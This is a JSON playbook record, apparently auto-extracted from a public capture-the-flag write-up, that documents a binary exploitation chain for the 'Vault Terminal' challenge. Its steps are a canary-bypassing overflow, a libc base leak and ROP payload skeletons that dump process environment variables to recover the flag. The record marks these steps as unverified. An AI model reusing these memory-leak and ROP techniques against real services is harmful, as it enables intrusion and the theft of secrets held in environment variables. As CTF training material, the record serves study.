@@ -1,0 +1,230 @@
+{
+  "id": "legeek117-battlectf2026-writeups-85f57d4e748c",
+  "technique_id": "TECH-36888D4C8D8048AC",
+  "name": "PWN#001 — Vault Terminal",
+  "category": "pwn",
+  "schema_category": "binary_exploitation",
+  "subcategory": "mitigations",
+  "platform": "Unknown",
+  "difficulty": "",
+  "os": "",
+  "services": [
+    "docker"
+  ],
+  "technologies": [
+    "Python",
+    "Docker"
+  ],
+  "description": "The title/objective (\"get a shell\") is a deliberate misdirection: seccomp makes the shell impossible, so the player must recognise that a read/write oracle is enough and turn to memory disclosure. This teaches the modern-CTF reality that system/execve are often denied and \"flag = file\" is an assumption. Putting the flag in the environment (injected via socat/docker FLAG=...) makes the environ dump the natural solve and rewards understanding of libc_start_main's stack layout (argc/argv/envp/auxv). Shipping libc + ld but *not* the matching main binary (remote is recompiled/shifted) forces real remote fingerprinting (GOT-slot identification by leak content, PLT scan) instead of \"plug offsets and go\".",
+  "concept": "The title/objective (\"get a shell\") is a deliberate misdirection: seccomp makes the shell impossible, so the player must recognise that a read/write oracle is enough and turn to memory disclosure. This teaches the modern-CTF reality that system/execve are often denied and \"flag = file\" is an assumption. Putting the flag in the environment (injected via socat/docker FLAG=...) makes the environ dump the natural solve and rewards understanding of libc_start_main's stack layout (argc/argv/envp/auxv). Shipping libc + ld but *not* the matching main binary (remote is recompiled/shifted) forces real remote fingerprinting (GOT-slot identification by leak content, PLT scan) instead of \"plug offsets and go\".",
+  "objective": "Reproduce the documented solution for PWN#001 — Vault Terminal and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "2. Leaking libc base",
+    "5. The working exploit (full chain)",
+    "5. The working exploit (full chain) (command 2)",
+    "5. The working exploit (full chain) (command 3)"
+  ],
+  "flag_method": {
+    "method": "Not explicitly documented in the source.",
+    "format": "<REDACTED_FLAG>"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "Legeek117/battlectf2026_writeups",
+    "url": "https://github.com/Legeek117/battlectf2026_writeups/blob/22ceb19d52c85bcfcd4bdc0c2395ebe352178bad/writeups/pwn/pwn001.md",
+    "author": "Legeek117",
+    "license": "not stated",
+    "path": "writeups/pwn/pwn001.md",
+    "commit": "22ceb19d52c85bcfcd4bdc0c2395ebe352178bad",
+    "retrieved_at": "2026-11-26T18:00:58.564377+00:00",
+    "content_sha256": "8ec3a084e38e77e5793d4a028d0d9907b3210a4d3ffd07f76643f0405589279b",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "b54c96ed8fa930da692ae5930f12b81fcd92340a2700dcaa240050bd280e7f72",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 1,
+      "passed": 1,
+      "failed": 0,
+      "skipped": 0,
+      "failures": []
+    },
+    "extractor_version": "3",
+    "format": "markdown",
+    "source_urls": [
+      "https://github.com/Legeek117/battlectf2026_writeups/blob/22ceb19d52c85bcfcd4bdc0c2395ebe352178bad/writeups/pwn/pwn001.md"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/Legeek117/battlectf2026_writeups/blob/22ceb19d52c85bcfcd4bdc0c2395ebe352178bad/writeups/pwn/pwn001.md"
+  ],
+  "source_repository": "Legeek117/battlectf2026_writeups",
+  "author": "Legeek117",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 1/1 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-26T18:00:58.564442+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently reproduced or executed in a challenge environment.",
+  "when": {
+    "signals": [
+      "PWN#001 — Vault Terminal",
+      "mitigations",
+      "Unknown"
+    ],
+    "services": [
+      "docker"
+    ],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "2-leaking-libc-base",
+      "phase": "analysis",
+      "title": "2. Leaking libc base",
+      "action": "0x403fc8 (remote) is stack_chk_fail@GOT, not read@GOT — verified by leaking it and puts()-ing the resolved pointer: it prints 48 85 ff 74 0b e9 46 fb ff ff, the exact system prologue (test rdi,rdi; je; jmp swapcontext+0x110). Therefore: Sanity check that must hold before doing anything else: puts(libc_base) prints \\x7fELF\\x02\\x01\\x01\\x03 (e_ident + EI_ABIVERSION=3). If it doesn't, the base is wrong. Stage-1 payload (name read, 73 bytes): puts stops at the NUL of the canary's first byte → we read\n\nDocumented artifact:\nlibc_base = leak(0x403fc8) - 0x1202b0     # __stack_chk_fail offset in the provided libc",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "[72×'B'][canary(8)][saved rbp(8)][G][__stack_chk_fail@GOT=0x403fc8][puts@plt=0x401040][LOOP]",
+      "next_step": "5. The working exploit (full chain)",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "5-the-working-exploit-full-chain",
+      "phase": "exploitation",
+      "title": "5. The working exploit (full chain)",
+      "action": "All in a single second-cycle payload (multi-stage read + consecutive write syscalls do work; the earlier crashes were the broken pop rsi/pop rdx, not the concept). Result (excerpt of the dump): Minimal Python (stdlib only, socket + struct) — see exploit_final.py (in the challenge working dir) for the runnable version. Skeleton:\n\nDocumented artifact:\n# cycle 1 : leak libc\nname(73)  = 72*'B' + canary + rbp + p64(G) + p64(0x403fc8) + p64(0x401040) + p64(LOOP)\n            -> parse 7 bytes -> libc_base = leak - 0x1202b0\n            -> assert puts(libc_base) == b\"\\x7fELF\\x02\\x01\\x01\\x03\"\n\n# cycle 2 : dump environ\nname(73)  = 72*'M' + canary + 8*'K'\npayload   = p64(pop_rdi) + p64(libc_base + 0x1eee28) + p64(puts@plt) + p64(LOOP)   # puts(environ)\n            -> envptr = unmangled 6 bytes (stack pointer, e.g. 0x7ffd...)\n\n# cycle 3 : walk the environ pointer table\nname(73)  = 72*'Z' + canary + 8*'K'\npayload   = p64(pop_rdi) + p64(1) + p64(pop_rsi) + p64(envptr)\n          + p64(pop_rdx) + p64(512)\n          + p64(pop_rax) + p64(1) + p64(syscall) + p64(LOOP)      # write(1, envptr, 512)\n            -> table of QWORD pointers (0x7f.. / 0x7ffd..)\n            -> for each qword ptr :\n                 write(1, ptr, 160) -> \"KEY=VALUE\"",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "5-the-working-exploit-full-chain-command-2",
+      "phase": "exploitation",
+      "title": "5. The working exploit (full chain) (command 2)",
+      "action": "All in a single second-cycle payload (multi-stage read + consecutive write syscalls do work; the earlier crashes were the broken pop rsi/pop rdx, not the concept). Result (excerpt of the dump): Minimal Python (stdlib only, socket + struct) — see exploit_final.py (in the challenge working dir) for the runnable version. Skeleton:\n\nDocumented artifact:\nHOSTNAME=6e642d5b60e9\nHOME=/nonexistent\nPATH=/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin\nPWD=<REDACTED_SECRET>\nFLAG=<REDACTED_FLAG>      <-- flag\nSOCAT_PID=232185\nSOCAT_VERSION={target_ip}",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "5-the-working-exploit-full-chain-command-3",
+      "phase": "exploitation",
+      "title": "5. The working exploit (full chain) (command 3)",
+      "action": "All in a single second-cycle payload (multi-stage read + consecutive write syscalls do work; the earlier crashes were the broken pop rsi/pop rdx, not the concept). Result (excerpt of the dump): Minimal Python (stdlib only, socket + struct) — see exploit_final.py (in the challenge working dir) for the runnable version. Skeleton:",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "# stage1: leak -> base ; assert puts(base)==b\"\\x7fELF\\x02\\x01\\x01\\x03\"\n# stage2: puts(environ) -> envptr\n# stage3: write(1, envptr, 512) -> pointer table\n#         then write(1, ptr, 160) per entry -> \"FLAG=<REDACTED_FLAG>\"",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "2-leaking-libc-base",
+      "phase": "analysis",
+      "title": "2. Leaking libc base",
+      "action": "0x403fc8 (remote) is stack_chk_fail@GOT, not read@GOT — verified by leaking it and puts()-ing the resolved pointer: it prints 48 85 ff 74 0b e9 46 fb ff ff, the exact system prologue (test rdi,rdi; je; jmp swapcontext+0x110). Therefore: Sanity check that must hold before doing anything else: puts(libc_base) prints \\x7fELF\\x02\\x01\\x01\\x03 (e_ident + EI_ABIVERSION=3). If it doesn't, the base is wrong. Stage-1 payload (name read, 73 bytes): puts stops at the NUL of the canary's first byte → we read\n\nDocumented artifact:\nlibc_base = leak(0x403fc8) - 0x1202b0     # __stack_chk_fail offset in the provided libc",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "[72×'B'][canary(8)][saved rbp(8)][G][__stack_chk_fail@GOT=0x403fc8][puts@plt=0x401040][LOOP]",
+      "next_step": "5. The working exploit (full chain)",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "5-the-working-exploit-full-chain",
+      "phase": "exploitation",
+      "title": "5. The working exploit (full chain)",
+      "action": "All in a single second-cycle payload (multi-stage read + consecutive write syscalls do work; the earlier crashes were the broken pop rsi/pop rdx, not the concept). Result (excerpt of the dump): Minimal Python (stdlib only, socket + struct) — see exploit_final.py (in the challenge working dir) for the runnable version. Skeleton:\n\nDocumented artifact:\n# cycle 1 : leak libc\nname(73)  = 72*'B' + canary + rbp + p64(G) + p64(0x403fc8) + p64(0x401040) + p64(LOOP)\n            -> parse 7 bytes -> libc_base = leak - 0x1202b0\n            -> assert puts(libc_base) == b\"\\x7fELF\\x02\\x01\\x01\\x03\"\n\n# cycle 2 : dump environ\nname(73)  = 72*'M' + canary + 8*'K'\npayload   = p64(pop_rdi) + p64(libc_base + 0x1eee28) + p64(puts@plt) + p64(LOOP)   # puts(environ)\n            -> envptr = unmangled 6 bytes (stack pointer, e.g. 0x7ffd...)\n\n# cycle 3 : walk the environ pointer table\nname(73)  = 72*'Z' + canary + 8*'K'\npayload   = p64(pop_rdi) + p64(1) + p64(pop_rsi) + p64(envptr)\n          + p64(pop_rdx) + p64(512)\n          + p64(pop_rax) + p64(1) + p64(syscall) + p64(LOOP)      # write(1, envptr, 512)\n            -> table of QWORD pointers (0x7f.. / 0x7ffd..)\n            -> for each qword ptr :\n                 write(1, ptr, 160) -> \"KEY=VALUE\"",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "5-the-working-exploit-full-chain-command-2",
+      "phase": "exploitation",
+      "title": "5. The working exploit (full chain) (command 2)",
+      "action": "All in a single second-cycle payload (multi-stage read + consecutive write syscalls do work; the earlier crashes were the broken pop rsi/pop rdx, not the concept). Result (excerpt of the dump): Minimal Python (stdlib only, socket + struct) — see exploit_final.py (in the challenge working dir) for the runnable version. Skeleton:\n\nDocumented artifact:\nHOSTNAME=6e642d5b60e9\nHOME=/nonexistent\nPATH=/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin\nPWD=<REDACTED_SECRET>\nFLAG=<REDACTED_FLAG>      <-- flag\nSOCAT_PID=232185\nSOCAT_VERSION={target_ip}",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "5-the-working-exploit-full-chain-command-3",
+      "phase": "exploitation",
+      "title": "5. The working exploit (full chain) (command 3)",
+      "action": "All in a single second-cycle payload (multi-stage read + consecutive write syscalls do work; the earlier crashes were the broken pop rsi/pop rdx, not the concept). Result (excerpt of the dump): Minimal Python (stdlib only, socket + struct) — see exploit_final.py (in the challenge working dir) for the runnable version. Skeleton:",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "# stage1: leak -> base ; assert puts(base)==b\"\\x7fELF\\x02\\x01\\x01\\x03\"\n# stage2: puts(environ) -> envptr\n# stage3: write(1, envptr, 512) -> pointer table\n#         then write(1, ptr, 160) per entry -> \"FLAG=<REDACTED_FLAG>\"",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "socat",
+    "python",
+    "file",
+    "docker"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-26T18:00:59.283962+00:00",
+  "updated_at": "2026-11-26T18:00:59.283975+00:00"
+}
